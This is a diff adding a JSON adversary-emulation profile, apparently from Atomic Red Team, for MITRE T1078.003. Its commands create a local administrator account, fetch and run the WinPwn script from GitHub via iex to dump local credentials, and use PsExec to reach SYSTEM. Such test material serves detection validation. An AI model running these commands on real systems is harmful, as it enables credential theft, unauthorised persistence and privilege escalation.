@@ -1,0 +1,50 @@
+{
+  "profile_id": "profile_t1078_003",
+  "name": "T1078.003: Valid Accounts: Local Accounts",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1078.003.",
+  "technique_ids": [
+    "T1078.003"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1078.003",
+      "technique_name": "Valid Accounts: Local Accounts",
+      "name": "Create local account with admin privileges",
+      "auto_generated_guid": "a524ce99-86de-4db6-b4f9-e08f35a47a15",
+      "executor": "command_prompt",
+      "command": "net user art-test /add\nnet user art-test #{password}\nnet localgroup administrators art-test /add"
+    },
+    {
+      "technique_id": "T1078.003",
+      "technique_name": "Valid Accounts: Local Accounts",
+      "name": "WinPwn - Loot local Credentials - powerhell kittie",
+      "auto_generated_guid": "9e9fd066-453d-442f-88c1-ad7911d32912",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nobfuskittiedump -consoleoutput -noninteractive"
+    },
+    {
+      "technique_id": "T1078.003",
+      "technique_name": "Valid Accounts: Local Accounts",
+      "name": "WinPwn - Loot local Credentials - Safetykatz",
+      "auto_generated_guid": "e9fdb899-a980-4ba4-934b-486ad22e22f4",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nsafedump -consoleoutput -noninteractive"
+    },
+    {
+      "technique_id": "T1078.003",
+      "technique_name": "Valid Accounts: Local Accounts",
+      "name": "Use PsExec to elevate to NT Authority\\SYSTEM account",
+      "auto_generated_guid": "6904235f-0f55-4039-8aed-41c300ff7733",
+      "executor": "command_prompt",
+      "command": "\"PathToAtomicsFolder\\..\\ExternalPayloads\\PsExec.exe\" -accepteula -s %COMSPEC% /c whoami\n"
+    }
+  ]
+}
